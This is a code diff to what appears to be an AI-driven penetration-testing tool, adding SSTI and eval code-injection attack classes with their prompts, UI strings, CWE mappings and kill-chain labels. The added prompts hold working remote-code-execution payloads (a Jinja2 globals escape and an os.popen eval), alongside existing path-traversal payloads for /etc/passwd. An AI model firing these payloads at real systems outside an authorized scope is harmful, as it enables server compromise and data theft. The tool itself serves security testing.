@@ -75,8 +75,19 @@ REAL_LLM_CLASSES = {
                   "Test for path traversal with an HTTP GET request to /file with query param name. "
                   "Payloads: '../../../../../../etc/passwd' and URL-encoded variants. Only report if the "
                   "response contains /etc/passwd contents (a line starting with root:x:0:0:)."},
+    "ssti": {"stage": "ssti", "instruction":
+             "Test for server-side template injection (SSTI -> RCE) with an HTTP GET request to /render "
+             "with query param tpl (this target renders tpl as a Jinja2 template). First confirm with "
+             "tpl={{7*7}} (a vulnerable response shows 49, not the literal text). Then escalate to code "
+             "execution with tpl={{cycler.__init__.__globals__.os.popen('id').read()}} . Only report if a "
+             "response shows evaluated output (49) or real command output (e.g. uid=... from id)."},
+    "code_injection": {"stage": "code_injection", "instruction":
+                       "Test for code injection (eval -> RCE) with an HTTP GET request to /calc with query "
+                       "param expr (this target eval()s expr). First confirm with expr=7*7 (response 49). "
+                       "Then escalate with expr=__import__('os').popen('id').read() . Only report if a "
+                       "response shows evaluated output or real command output (e.g. uid=... from id)."},
 }
-REAL_LLM_DEFAULT_CLASSES = ["sqli", "cmdi", "traversal"]
+REAL_LLM_DEFAULT_CLASSES = ["sqli", "cmdi", "traversal", "ssti", "code_injection"]
 
 SCENARIOS = {
     "single": {
@@ -462,6 +473,8 @@ I18N = {
         "goalTitle": "ゴール", "goalNone": "(指定しない=全クラス網羅)",
         "goalSqli": "認証を突破して管理者になる(SQLi)",
         "goalCmdi": "サーバーでコマンド実行・権限確認(RCE)",
+        "goalSsti": "テンプレート注入でコード実行(SSTI→RCE)",
+        "goalCode": "eval悪用でコード実行(コードインジェクション→RCE)",
         "goalTrav": "機密ファイルを読む(パストラバーサル)",
         "goalAll": "全部ためす(SQLi/cmdi/traversal)",
         "goalHint": "対象(スコープ)は上のTARGET。選ぶと本物LLM実行の攻撃クラスがそのゴールに絞られます(recon→報告は共通)。",
@@ -519,6 +532,8 @@ I18N = {
         "goalTitle": "Goal", "goalNone": "(unset = all classes)",
         "goalSqli": "Bypass auth, become admin (SQLi)",
         "goalCmdi": "Run commands on the server, check privilege (RCE)",
+        "goalSsti": "Template injection to code exec (SSTI -> RCE)",
+        "goalCode": "Abuse eval to code exec (code injection -> RCE)",
         "goalTrav": "Read secret files (path traversal)",
         "goalAll": "Try everything (SQLi/cmdi/traversal)",
         "goalHint": "Scope = the TARGET above. Picking a goal narrows the real-LLM attack classes to it (recon/report stay).",
@@ -930,6 +945,8 @@ PAGE = """
       <option value="">{{ t.goalNone }}</option>
       <option value="sqli">{{ t.goalSqli }}</option>
       <option value="cmdi">{{ t.goalCmdi }}</option>
+      <option value="ssti">{{ t.goalSsti }}</option>
+      <option value="code_injection">{{ t.goalCode }}</option>
       <option value="traversal">{{ t.goalTrav }}</option>
       <option value="all">{{ t.goalAll }}</option>
     </select>
@@ -2946,6 +2963,8 @@ CLASS_FRAMEWORK = {
     "8patterns": ("A03:2021-Injection", "CWE-89"),
     "sqli": ("A03:2021-Injection", "CWE-89"),
     "cmdi": ("A03:2021-Injection", "CWE-78"),
+    "ssti": ("A03:2021-Injection", "CWE-1336"),
+    "code_injection": ("A03:2021-Injection", "CWE-94"),
     "traversal": ("A01:2021-Broken Access Control", "CWE-22"),
     "xss": ("A03:2021-Injection", "CWE-79"),
     "ssrf": ("A10:2021-SSRF", "CWE-918"),
@@ -2997,6 +3016,8 @@ OWASP_DESC_EN = {
 CWE_DESC = {
     "CWE-89": "SQLインジェクション: 入力をSQL文に直接連結してしまう弱点",
     "CWE-78": "OSコマンドインジェクション: 入力をシェルコマンドに連結してしまう弱点",
+    "CWE-1336": "SSTI(テンプレートインジェクション): 入力をテンプレートとして評価し任意コード実行に至る弱点",
+    "CWE-94": "コードインジェクション: 入力をeval等でコードとして実行してしまう弱点",
     "CWE-22": "パストラバーサル: ../等で公開範囲外のファイルにアクセスできる弱点",
     "CWE-79": "クロスサイトスクリプティング(XSS): 入力を無害化せずHTMLに出力する弱点",
     "CWE-918": "SSRF: サーバーが任意URLへリクエストしてしまう弱点",
@@ -3014,6 +3035,8 @@ CWE_DESC = {
 CWE_DESC_EN = {
     "CWE-89": "SQL injection: input concatenated straight into SQL",
     "CWE-78": "OS command injection: input concatenated into a shell command",
+    "CWE-1336": "SSTI: input evaluated as a template, leading to code execution",
+    "CWE-94": "Code injection: input executed as code via eval and similar",
     "CWE-22": "path traversal: ../ reaches files outside the public dir",
     "CWE-79": "cross-site scripting: input written into HTML unescaped",
     "CWE-918": "SSRF: server makes requests to an attacker-chosen URL",
@@ -3340,14 +3363,15 @@ def _derive_killchains(host: str, ports: list, findings: list) -> list:
         return {"label": ja, "label_en": en, "kind": kind}
 
     # 1) Full host takeover: any RCE primitive, optionally staged by a foothold.
-    rce = [k for k in ("cmdi", "deserialize") if k in keys]
+    rce = [k for k in ("cmdi", "ssti", "code_injection", "deserialize") if k in keys]
     if rce:
         steps = [step(f"recon: 開放面 {entry}", f"recon: surface {entry_en}", "recon")]
         if "traversal" in keys:
             steps.append(step("traversal: 設定/ソース流出で内部構造を把握", "traversal: leak config/source to map internals"))
         if "sqli" in keys or "8patterns" in keys:
             steps.append(step("SQLi: 認証バイパスで足がかり", "SQLi: auth bypass foothold"))
-        label = " / ".join({"cmdi": "cmdi", "deserialize": "deserialize"}[k] for k in rce)
+        _rce_lbl = {"cmdi": "cmdi", "ssti": "SSTI", "code_injection": "code-injection", "deserialize": "deserialize"}
+        label = " / ".join(_rce_lbl[k] for k in rce)
         steps.append(step(f"{label}: 任意コード実行(root)", f"{label}: arbitrary code exec (root)", "impact"))
         steps.append(step("横展開・バックドア常駐 → サーバー完全掌握", "lateral movement + backdoor -> full host takeover", "impact"))
         ck = list(rce) + [k for k in ("traversal", "sqli", "8patterns") if k in keys]
